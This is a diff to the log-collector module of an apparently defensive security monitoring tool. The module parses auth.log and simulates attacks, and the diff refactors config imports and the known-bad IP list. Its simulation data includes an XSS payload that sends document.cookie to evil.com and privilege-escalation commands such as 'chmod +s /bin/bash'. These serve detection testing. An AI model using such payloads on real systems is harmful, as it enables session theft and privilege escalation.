@@ -2,14 +2,13 @@
 Log Collectors — real auth.log parser + simulation engine (8 attack types).
 """
 import ipaddress
-import os
 import random
 import re
 import uuid
 from datetime import datetime, timezone
 from zoneinfo import ZoneInfo
 from database.store import add_log
-from config import settings
+from config import KNOWN_BAD_IPS, get_env, settings
 
 ATTACK_IPS = ["192.168.1.105", "10.0.0.44", "172.16.0.23",
               "45.33.32.156",  "198.51.100.22", "185.220.101.0"]
@@ -28,11 +27,7 @@ XSS_PAYLOADS = [
     "POST /post body=<img src=x onerror=fetch('http://evil.com?c='+document.cookie)>",
     "GET /name=<svg onload=alert(1)>",
 ]
-C2_IPS   = [
-    "45.33.32.156", "198.51.100.22", "203.0.113.99", "91.108.4.0",
-    "141.98.10.0", "185.220.101.0", "5.188.206.0", "193.32.162.0",
-    "80.82.77.0", "23.129.64.0", "162.247.74.0", "199.87.154.0",
-]
+C2_IPS = sorted(KNOWN_BAD_IPS)
 PRIV_CMDS = ["sudo su -", "chmod +s /bin/bash", "/etc/sudoers", "passwd root"]
 _malware_simulation_index = 0
 
@@ -61,7 +56,7 @@ _APACHE_ACCESS = re.compile(
 
 def _normalize_syslog_timestamp(value):
     """Normalize syslog timestamps from the configured log timezone to UTC."""
-    log_timezone = ZoneInfo(os.getenv("SENTINEL_LOG_TIMEZONE", "UTC"))
+    log_timezone = ZoneInfo(get_env("LOG_TIMEZONE", "UTC"))
     try:
         parsed = datetime.fromisoformat(value.replace('Z', '+00:00'))
         if parsed.tzinfo is None:
